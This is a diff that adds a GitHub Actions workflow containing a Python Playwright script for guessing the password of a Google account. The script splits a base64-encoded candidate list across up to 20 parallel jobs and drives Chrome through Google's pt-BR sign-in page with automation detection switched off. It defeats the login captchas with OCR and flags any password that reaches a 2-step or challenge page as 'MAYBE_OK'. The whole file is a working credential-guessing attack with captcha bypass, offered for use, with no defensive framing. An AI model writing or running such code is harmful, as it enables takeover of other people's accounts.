@@ -1,0 +1,147 @@
+name: goracle136cap
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+      legs:
+        required: true
+      perleg:
+        required: true
+jobs:
+  g:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        leg: ${{ fromJSON(inputs.legs) }}
+    steps:
+      - name: prep
+        run: |
+          { echo "${{ inputs.b64cands }}" | base64 -d; echo; } > /tmp/cands.txt
+          wc -l /tmp/cands.txt
+          cat > /tmp/gcap136.py <<'PYEOF'
+          import time, os, traceback
+          from playwright.sync_api import sync_playwright
+          import ddddocr
+          email=os.environ['G_EMAIL']; leg=int(os.environ['G_LEG']); per=int(os.environ['G_PER'])
+          allc=[l.rstrip('\n') for l in open('/tmp/cands.txt') if l.strip()]
+          pws=allc[leg*per:(leg+1)*per]
+          ocr=ddddocr.DdddOcr(show_ad=False)
+          def gettxt(page):
+              try: return page.inner_text('body')[:900].replace('\n',' / ')
+              except Exception: return ''
+          def emit(pw,v):
+              print('RESULT', email, 'PW='+pw, 'VERDICT='+v, flush=True)
+          def vis(page, sel):
+              try:
+                  loc=page.locator(sel+':visible')
+                  return loc.first if loc.count()>0 else None
+              except Exception:
+                  return None
+          def has_vis(page, sel):
+              try: return page.locator(sel+':visible').count()>0
+              except Exception: return False
+          def click_next(page):
+              for sel in ['#identifierNext:visible','#passwordNext:visible','button:has-text("Avançar"):visible','button:has-text("Next"):visible']:
+                  loc=vis(page, sel)
+                  if loc is not None:
+                      try:
+                          loc.click(); return True
+                      except Exception: pass
+              try:
+                  page.keyboard.press('Enter'); return True
+              except Exception: return False
+          def solve_cap(page, ctx, tag):
+              try:
+                  img=vis(page, '#captchaimg')
+                  ca=vis(page, '#ca')
+                  if img is None or ca is None: return False
+                  src=img.get_attribute('src') or ''
+                  if src.startswith('/'): src='https://accounts.google.com'+src
+                  r=ctx.request.get(src)
+                  body=r.body()
+                  guess=ocr.classification(body)
+                  print('CAPOCR', tag, 'len', len(body), 'guess', repr(guess), flush=True)
+                  ca.click(); ca.fill(guess)
+                  return True
+              except Exception as e:
+                  print('CAPERR', tag, repr(e)[:120], flush=True); return False
+          try:
+            with sync_playwright() as p:
+              exe=next((x for x in ['/usr/bin/google-chrome','/usr/bin/google-chrome-stable','/usr/bin/chromium','/usr/bin/chromium-browser'] if os.path.exists(x)), None)
+              b=p.chromium.launch(headless=False, executable_path=exe, args=['--no-sandbox','--disable-blink-features=AutomationControlled','--use-angle=swiftshader','--enable-unsafe-swiftshader','--ignore-gpu-blocklist','--enable-webgl','--lang=pt-BR'])
+              ctx=b.new_context(locale='pt-BR', timezone_id='America/Sao_Paulo', viewport={'width':1280,'height':900})
+              page=ctx.new_page()
+              page.goto('https://accounts.google.com/signin/v2/identifier?hl=pt-BR&flowName=GlifWebSignIn&flowEntry=ServiceLogin', wait_until='domcontentloaded', timeout=60000)
+              time.sleep(2.5)
+              page.fill('input[name=identifier]', email)
+              time.sleep(0.4)
+              click_next(page)
+              # reach password step, solving identifier-page captcha if shown
+              reached=False
+              for cyc in range(8):
+                  time.sleep(1.5)
+                  if has_vis(page, 'input[name=Passwd]'):
+                      reached=True; break
+                  if has_vis(page, '#captchaimg'):
+                      solve_cap(page, ctx, 'id%d'%cyc)
+                      time.sleep(0.3)
+                      click_next(page)
+                  # else wait
+              if not reached:
+                  print('LEGFAIL NO_PW_PAGE', leg, gettxt(page)[:200], flush=True); b.close(); raise SystemExit
+              print('REACHED_PWD', leg, page.url[:150], flush=True)
+              done=False
+              for pw in pws:
+                  got=False
+                  for cyc in range(6):
+                      if has_vis(page, '#captchaimg') and has_vis(page, '#ca'):
+                          solve_cap(page, ctx, 'pw%d'%cyc)
+                          time.sleep(0.2)
+                      inp=vis(page, 'input[name=Passwd]')
+                      if inp is None:
+                          time.sleep(1.0); inp=vis(page, 'input[name=Passwd]')
+                      if inp is None: break
+                      try:
+                          inp.click(); inp.fill(pw)
+                      except Exception as e:
+                          print('FILLERR', repr(e)[:100], flush=True); break
+                      click_next(page)
+                      t2=''; u=''
+                      for _ in range(16):
+                          time.sleep(0.5)
+                          t2=gettxt(page); u=page.url; tl=t2.lower()
+                          if any(k in tl for k in ['incorreta','incorrect','errada','tente de novo','tente novamente']): break
+                          if '/challenge/' in u and 'challenge/pwd' not in u: break
+                          if 'verifique' in tl or '2 etapas' in tl or 'código' in tl: break
+                          if has_vis(page, '#captchaimg') and cyc>0: pass
+                      tl=t2.lower()
+                      print('STEP2', pw, 'URL', u[:160], 'TEXT', t2[:260], flush=True)
+                      if any(k in tl for k in ['incorreta','incorrect','errada','tente de novo','tente novamente']):
+                          emit(pw,'WRONG'); got=True; break
+                      elif '/challenge/' in u and 'challenge/pwd' not in u:
+                          emit(pw,'MAYBE_OK'); got=True; done=True; break
+                      elif 'verifique' in tl or '2 etapas' in tl or 'código' in tl:
+                          emit(pw,'MAYBE_OK'); got=True; done=True; break
+                      elif has_vis(page, '#captchaimg'):
+                          continue
+                      else:
+                          continue
+                  if not got:
+                      emit(pw,'UNKNOWN')
+                  if done: break
+                  time.sleep(0.4)
+              b.close()
+          except SystemExit: pass
+          except Exception as e:
+              traceback.print_exc(); print('LEGFAIL EXC', repr(e)[:150], flush=True)
+          PYEOF
+      - name: install
+        run: python3 -m pip install -q playwright ddddocr && echo PW_OK || true
+      - name: run
+        run: xvfb-run -a env G_EMAIL="${{ inputs.email }}" G_LEG="${{ matrix.leg }}" G_PER="${{ inputs.perleg }}" python3 /tmp/gcap136.py
